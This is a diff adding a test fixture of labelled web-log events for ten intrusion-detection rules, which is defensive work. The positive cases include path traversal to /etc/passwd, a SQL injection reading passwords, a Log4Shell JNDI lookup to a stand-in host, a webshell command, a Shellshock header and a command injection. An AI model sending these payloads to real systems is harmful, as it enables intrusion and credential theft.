@@ -1,0 +1,20 @@
+{"rule": "01_path_traversal.yml", "expect": true, "event": {"cs-uri-stem": "/download", "cs-uri-query": "file=../../../../etc/passwd", "sc-status": "200"}}
+{"rule": "01_path_traversal.yml", "expect": false, "event": {"cs-uri-stem": "/download", "cs-uri-query": "file=report.pdf", "sc-status": "200"}}
+{"rule": "02_sqli_patterns.yml", "expect": true, "event": {"cs-uri-stem": "/products", "cs-uri-query": "id=1 UNION SELECT username,password FROM users"}}
+{"rule": "02_sqli_patterns.yml", "expect": false, "event": {"cs-uri-stem": "/products", "cs-uri-query": "id=42"}}
+{"rule": "03_log4shell_jndi.yml", "expect": true, "event": {"cs-uri-stem": "/", "cs-uri-query": "x=${jndi:ldap://203.0.113.5/a}", "c-useragent": "curl/8.0"}}
+{"rule": "03_log4shell_jndi.yml", "expect": false, "event": {"cs-uri-stem": "/", "cs-uri-query": "x=1", "c-useragent": "Mozilla/5.0"}}
+{"rule": "04_webshell_access.yml", "expect": true, "event": {"cs-uri-stem": "/uploads/a8f.php", "cs-uri-query": "cmd=whoami"}}
+{"rule": "04_webshell_access.yml", "expect": false, "event": {"cs-uri-stem": "/uploads/logo.png", "cs-uri-query": "v=2"}}
+{"rule": "05_scanner_user_agents.yml", "expect": true, "event": {"cs-uri-stem": "/", "c-useragent": "sqlmap/1.7.2#stable (https://sqlmap.org)"}}
+{"rule": "05_scanner_user_agents.yml", "expect": false, "event": {"cs-uri-stem": "/", "c-useragent": "Mozilla/5.0 (X11; Linux x86_64)"}}
+{"rule": "06_sensitive_file_probe.yml", "expect": true, "event": {"cs-uri-stem": "/.env", "sc-status": "404"}}
+{"rule": "06_sensitive_file_probe.yml", "expect": false, "event": {"cs-uri-stem": "/index.html", "sc-status": "200"}}
+{"rule": "07_shellshock.yml", "expect": true, "event": {"cs-uri-stem": "/cgi-bin/status", "c-useragent": "() { :;}; /bin/bash -c 'id'"}}
+{"rule": "07_shellshock.yml", "expect": false, "event": {"cs-uri-stem": "/cgi-bin/status", "c-useragent": "curl/8.0"}}
+{"rule": "08_command_injection_chars.yml", "expect": true, "event": {"cs-uri-stem": "/ping", "cs-uri-query": "host=127.0.0.1;cat /etc/passwd"}}
+{"rule": "08_command_injection_chars.yml", "expect": false, "event": {"cs-uri-stem": "/ping", "cs-uri-query": "host=127.0.0.1"}}
+{"rule": "09_error_burst_404.yml", "expect": true, "event": {"cs-uri-stem": "/admin.php", "sc-status": "404"}}
+{"rule": "09_error_burst_404.yml", "expect": false, "event": {"cs-uri-stem": "/", "sc-status": "200"}}
+{"rule": "10_login_bruteforce.yml", "expect": true, "event": {"cs-method": "POST", "cs-uri-stem": "/login", "sc-status": "401"}}
+{"rule": "10_login_bruteforce.yml", "expect": false, "event": {"cs-method": "GET", "cs-uri-stem": "/login", "sc-status": "200"}}
